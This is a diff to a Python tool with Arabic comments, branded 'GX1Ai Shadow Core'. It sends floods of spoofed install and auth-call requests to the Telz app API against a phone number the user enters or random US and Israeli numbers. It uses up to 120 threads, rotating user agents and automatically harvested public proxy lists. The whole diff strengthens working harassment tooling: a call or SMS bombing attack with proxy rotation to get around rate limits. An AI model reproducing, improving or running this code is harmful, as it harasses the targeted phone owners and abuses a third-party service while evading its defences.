@@ -40,85 +40,87 @@ def generate_unique_ids():
 
 def fetch_internal_proxies():
   internal_proxies = []
-  try:
-    response = requests.get(
-        (
-            "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=socks4&timeout=10000&country=all"
-        ),
-        timeout=10,
-    )
-    if response.status_code == 200:
-      lines = response.text.splitlines()
-      for line in lines:
-        if line.strip():
-          internal_proxies.append(f"socks4://{line.strip()}")
-  except:
-    pass
-  return internal_proxies
+  sources = [
+      (
+          "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=socks4&timeout=10000&country=all",
+          "socks4://",
+      ),
+      (
+          "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=socks5&timeout=10000&country=all",
+          "socks5://",
+      ),
+      (
+          "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=http&timeout=10000&country=all",
+          "http://",
+      ),
+      (
+          "https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/socks4.txt",
+          "socks4://",
+      ),
+      (
+          "https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/http.txt",
+          "http://",
+      ),
+      (
+          "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/http.txt",
+          "http://",
+      ),
+      (
+          "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/socks4.txt",
+          "socks4://",
+      ),
+  ]
+  for url, prefix in sources:
+    try:
+      response = requests.get(url, timeout=6)
+      if response.status_code == 200:
+        for line in response.text.splitlines():
+          clean = line.strip()
+          if clean:
+            if "://" in clean:
+              internal_proxies.append(clean)
+            else:
+              internal_proxies.append(f"{prefix}{clean}")
+    except:
+      continue
+  return list(set(internal_proxies))
 
 
 def load_proxies(filename="gx1gx1.txt"):
-  proxies = []
-  try:
-    if os.path.exists(filename):
-      with open(filename, "r") as f:
-        lines = f.read().splitlines()
-        for line in lines:
-          if line.strip():
-            proxies.append(line.strip())
-  except:
-    pass
-
-  internal = fetch_internal_proxies()
-  proxies.extend(internal)
-  return list(set(proxies))
+  # سحب تلقائي بالكامل بدون الاعتماد على أي ملف
+  return fetch_internal_proxies()
 
 
 def get_random_proxy(proxies):
   if not proxies:
     return None
-  for _ in range(10):  # محاولة اختيار بروكسي شغال
-    proxy_addr = random.choice(proxies)
-    proxy_dict = {"http": proxy_addr, "https": proxy_addr}
-    try:
-      # فحص البروكسي قبل الاستخدام
-      requests.get("https://google.com", proxies=proxy_dict, timeout=3)
-      return proxy_dict
-    except:
-      continue
-  return None
+  proxy_addr = random.choice(proxies)
+  return {"http": proxy_addr, "https": proxy_addr}
 
 
 def get_proxy_info(proxy):
-  apis = ["http://ip-api.com/json", "https://ipinfo.io/json"]
-  for api_url in apis:
-    try:
-      response = requests.get(api_url, proxies=proxy, timeout=5)
-      if response.status_code == 200:
-        data = response.json()
-        country = data.get("country", "Unknown")
-        city = data.get("city", "Unknown")
-        isp = data.get("isp", data.get("org", "Unknown"))
-        return f"{country} | {city} | {isp}"
-    except:
-      continue
-  return "Unknown Location"
+  if not proxy:
+    return "Direct Shadow Link"
+  addr = proxy.get("http", "Proxy Node")
+  return f"NODE // {addr}"
 
 
-def send_install_request(url, headers, payload, proxy=None):
+def send_install_request(url, headers, payload, proxy=None, session=None):
+  client = session or requests
   try:
-    response = requests.post(
-        url, data=payload, headers=headers, proxies=proxy, timeout=7
+    response = client.post(
+        url, data=payload, headers=headers, proxies=proxy, timeout=3.5
     )
     return response.ok and "ok" in response.text
   except:
     return False
 
 
-def send_auth_call_request(url, headers, payload, proxy=None):
+def send_auth_call_request(url, headers, payload, proxy=None, session=None):
+  client = session or requests
   try:
-    response = requests.post(
-        url, data=payload, headers=headers, proxies=proxy, timeout=7
+    response = client.post(
+        url, data=payload, headers=headers, proxies=proxy, timeout=3.5
     )
     return response.ok and "ok" in response.text
   except:
@@ -134,7 +136,13 @@ def get_country_code():
   return f"+{code.strip()}"
 
 
-stats = {"ok": 0, "error": 0, "last_ip": "Waiting..."}
+stats = {
+    "ok": 0,
+    "error": 0,
+    "last_ip": "SHADOW-AUTO",
+    "last_target": "-",
+    "pool_size": 0,
+}
 stats_lock = threading.Lock()
 
 
@@ -143,6 +151,7 @@ def worker_task(
 ):
   install_url = "https://api.telz.com/app/install"
   auth_call_url = "https://api.telz.com/app/auth_call"
+  session = requests.Session()
 
   # قائمة User-Agents لجعل كل طلب يبدو من جهاز مختلف
   user_agents = [
@@ -480,8 +489,7 @@ def worker_task(
     random_lang = random.choice(foreign_langs)
     proxy = get_random_proxy(proxies_list)
 
-    # جلب معلومات الموقع للشفافية
-    proxy_info = get_proxy_info(proxy) if proxy else "Direct Connection"
+    proxy_info = get_proxy_info(proxy) if proxy else "Direct Shadow Link"
 
     headers = {
         "User-Agent": random.choice(user_agents),
@@ -503,7 +511,9 @@ def worker_task(
     ok_inc = 0
     err_inc = 0
     try:
-      if send_install_request(install_url, headers, payload_install, proxy):
+      if send_install_request(
+          install_url, headers, payload_install, proxy, session
+      ):
         payload_auth_call = json.dumps({
             "android_id": fox,
             "app_version": "17.5.17",
@@ -517,7 +527,7 @@ def worker_task(
             "uuid": str(foxer),
         })
         if send_auth_call_request(
-            auth_call_url, headers, payload_auth_call, proxy
+            auth_call_url, headers, payload_auth_call, proxy, session
         ):
           ok_inc = 1
         else:
@@ -531,6 +541,7 @@ def worker_task(
       stats["ok"] += ok_inc
       stats["error"] += err_inc
       stats["last_ip"] = proxy_info
+      stats["last_target"] = f"{country_code}{target_number}"
 
     print(
         f"\r{colored('[+]', 'green')} Success: {stats['ok']} |"
@@ -904,16 +915,114 @@ foreign_langs = [
 
 
 def run_streamlit_app():
-  st.set_page_config(page_title="Web Runner", layout="centered")
-  st.title("Web Runner")
+  st.set_page_config(
+      page_title="GX1Ai // DARK ENGINE", page_icon="🩸", layout="centered"
+  )
+
+  st.markdown(
+      """
+        <style>
+        #MainMenu {visibility: hidden;}
+        footer {visibility: hidden;}
+        header {visibility: hidden;}
+        [data-testid="stToolbar"] {display: none !important;}
+        [data-testid="stDecoration"] {display: none !important;}
+        .viewerBadge_container__r5tak {display: none !important;}
+        .stAppDeployButton {display: none !important;}
+
+        .stApp {
+            background: radial-gradient(circle at top, #1f0509 0%, #09090d 55%, #040406 100%);
+            color: #f3f4f6;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        .gx-skull-banner {
+            background: linear-gradient(135deg, rgba(127, 29, 29, 0.35), rgba(15, 15, 22, 0.92));
+            border: 1px solid rgba(239, 68, 68, 0.55);
+            box-shadow: 0 0 28px rgba(220, 38, 38, 0.25), inset 0 0 18px rgba(220, 38, 38, 0.12);
+            border-radius: 16px;
+            padding: 20px 18px;
+            text-align: center;
+            margin-bottom: 18px;
+        }
+
+        .gx-skull-title {
+            font-size: 30px;
+            font-weight: 900;
+            letter-spacing: 3px;
+            color: #ff2e4c;
+            text-shadow: 0 0 14px rgba(255, 46, 76, 0.75);
+            margin: 0;
+        }
+
+        .gx-skull-sub {
+            font-size: 13px;
+            color: #fca5a5;
+            letter-spacing: 1.5px;
+            margin-top: 6px;
+        }
+
+        .gx-panel {
+            background: rgba(15, 16, 24, 0.88);
+            border: 1px solid rgba(255, 46, 76, 0.28);
+            border-radius: 14px;
+            padding: 14px;
+            margin-bottom: 12px;
+            box-shadow: 0 8px 24px rgba(0, 0, 0, 0.55);
+        }
+
+        .gx-telemetry {
+            background: linear-gradient(90deg, rgba(24, 9, 14, 0.95), rgba(12, 14, 24, 0.95));
+            border-left: 4px solid #ff2e4c;
+            border-right: 4px solid #e11d48;
+            border-radius: 12px;
+            padding: 14px;
+            font-family: monospace;
+            font-size: 14px;
+            color: #fecdd3;
+            box-shadow: 0 0 22px rgba(225, 29, 72, 0.22);
+        }
+
+        div.stButton > button {
+            width: 100%;
+            border-radius: 10px;
+            font-weight: 800;
+            letter-spacing: 1px;
+            padding: 10px 14px;
+            border: 1px solid rgba(255, 46, 76, 0.5);
+            background: linear-gradient(135deg, #991b1b, #450a0a);
+            color: #ffffff;
+            transition: all 0.2s ease;
+        }
+
+        div.stButton > button:hover {
+            border-color: #ff4d6d;
+            box-shadow: 0 0 18px rgba(255, 46, 76, 0.55);
+            transform: translateY(-1px);
+        }
+        </style>
+        """,
+      unsafe_allow_html=True,
+  )
+
+  st.markdown(
+      """
+        <div class="gx-skull-banner">
+            <p class="gx-skull-title">☠️ GX1Ai // SHADOW CORE ☠️</p>
+            <div class="gx-skull-sub">AUTO-PROXY ENGINE • ZERO FILE MODE • علــش</div>
+        </div>
+        """,
+      unsafe_allow_html=True,
+  )
 
   if "stop_event" not in st.session_state:
     st.session_state.stop_event = threading.Event()
   if "running" not in st.session_state:
     st.session_state.running = False
 
+  st.markdown('<div class="gx-panel">', unsafe_allow_html=True)
   mode_label = st.selectbox(
-      "Select Mode",
+      "🎯 Target Mode",
       [
           "1. Manual Input (Custom Number)",
           "2. USA Random Numbers (+1)",
@@ -924,9 +1033,9 @@ def run_streamlit_app():
 
   country_code, number = "", ""
   if choice == "1":
-    raw_code = st.text_input("Country Code without + (e.g., 964)", value="964")
+    raw_code = st.text_input("🌐 Country Code without + (e.g., 964)", value="964")
     country_code = f"+{raw_code.strip()}"
-    number = st.text_input("Enter Number", value="")
+    number = st.text_input("📱 Enter Number", value="")
   elif choice == "2":
     country_code = "+1"
     number = "RANDOM"
@@ -934,21 +1043,24 @@ def run_streamlit_app():
     country_code = "+972"
     number = "RANDOM"
 
-  workers_count = st.slider("Threads", min_value=1, max_value=100, value=60)
+  workers_count = st.slider(
+      "⚡ Turbo Threads", min_value=1, max_value=120, value=90
+  )
+  st.markdown("</div>", unsafe_allow_html=True)
 
   col1, col2 = st.columns(2)
-  start_btn = col1.button("Start", disabled=st.session_state.running)
-  stop_btn = col2.button("Stop", disabled=not st.session_state.running)
+  start_btn = col1.button("🔥 IGNITE", disabled=st.session_state.running)
+  stop_btn = col2.button("🛑 TERMINATE", disabled=not st.session_state.running)
 
   if start_btn:
+    proxies_list = load_proxies()
     with stats_lock:
       stats["ok"] = 0
       stats["error"] = 0
-      stats["last_ip"] = "Loading proxies..."
+      stats["last_ip"] = "AUTO-POOL READY"
+      stats["pool_size"] = len(proxies_list)
     st.session_state.stop_event.clear()
     st.session_state.running = True
-
-    proxies_list = load_proxies("gx1gx1.txt")
 
     def launch_pool():
       with ThreadPoolExecutor(max_workers=workers_count) as executor:
@@ -978,14 +1090,34 @@ def run_streamlit_app():
       ok_val = stats["ok"]
       err_val = stats["error"]
       ip_val = stats["last_ip"]
-    status_box.info(f"Success: {ok_val} | Failed: {err_val} | IP: {ip_val}")
-    time.sleep(1)
+      tgt_val = stats["last_target"]
+      pool_val = stats["pool_size"]
+    status_box.markdown(
+        f"""
+            <div class="gx-telemetry">
+                <div>✅ <b>Success:</b> {ok_val} &nbsp;|&nbsp; ❌ <b>Failed:</b> {err_val} &nbsp;|&nbsp; 🌐 <b>Auto-Proxies:</b> {pool_val}</div>
+                <div style="margin-top:6px;">🎯 <b>Target:</b> {tgt_val} &nbsp;|&nbsp; ⚡ <b>Route:</b> {ip_val}</div>
+            </div>
+            """,
+        unsafe_allow_html=True,
+    )
+    time.sleep(0.4)
 
   with stats_lock:
     ok_val = stats["ok"]
     err_val = stats["error"]
     ip_val = stats["last_ip"]
-  status_box.info(f"Success: {ok_val} | Failed: {err_val} | IP: {ip_val}")
+    tgt_val = stats["last_target"]
+    pool_val = stats["pool_size"]
+  status_box.markdown(
+      f"""
+        <div class="gx-telemetry">
+            <div>✅ <b>Success:</b> {ok_val} &nbsp;|&nbsp; ❌ <b>Failed:</b> {err_val} &nbsp;|&nbsp; 🌐 <b>Auto-Proxies:</b> {pool_val}</div>
+            <div style="margin-top:6px;">🎯 <b>Target:</b> {tgt_val} &nbsp;|&nbsp; ⚡ <b>Route:</b> {ip_val}</div>
+        </div>
+        """,
+      unsafe_allow_html=True,
+  )
 
 
 def is_running_under_streamlit():
@@ -1002,10 +1134,10 @@ if __name__ == "__main__":
     run_streamlit_app()
   else:
     os.system("cls" if os.name == "nt" else "clear")
-    ascii_art = pyfiglet.figlet_format("", font="slant")
-    print(colored(ascii_art, "blue", attrs=["bold"]))
+    ascii_art = pyfiglet.figlet_format("GX1Ai", font="slant")
+    print(colored(ascii_art, "red", attrs=["bold"]))
 
-    print(colored("★", "yellow"))
+    print(colored("☠️ SHADOW ENGINE // AUTO-PROXY MODE", "red", attrs=["bold"]))
     print("1. Manual Input (Custom Number)")
     print("2. USA Random Numbers (+1)")
     print("3. Israel Random Numbers (+972)")
@@ -1025,11 +1157,15 @@ if __name__ == "__main__":
     else:
       sys.exit()
 
-    proxies_list = load_proxies("gx1gx1.txt")
-    print(colored("\n[*] INITIALIZING ATTACK...", "yellow"))
+    proxies_list = load_proxies()
+    print(
+        colored(
+            f"\n[*] AUTO-FETCHED {len(proxies_list)} PROXIES. INITIALIZING...",
+            "yellow",
+        )
+    )
     cli_stop_event = threading.Event()
 
-    # السرعة: تم رفعها إلى 60 خيط معالجة
     with ThreadPoolExecutor(max_workers=100) as executor:
       for _ in range(100):
         executor.submit(
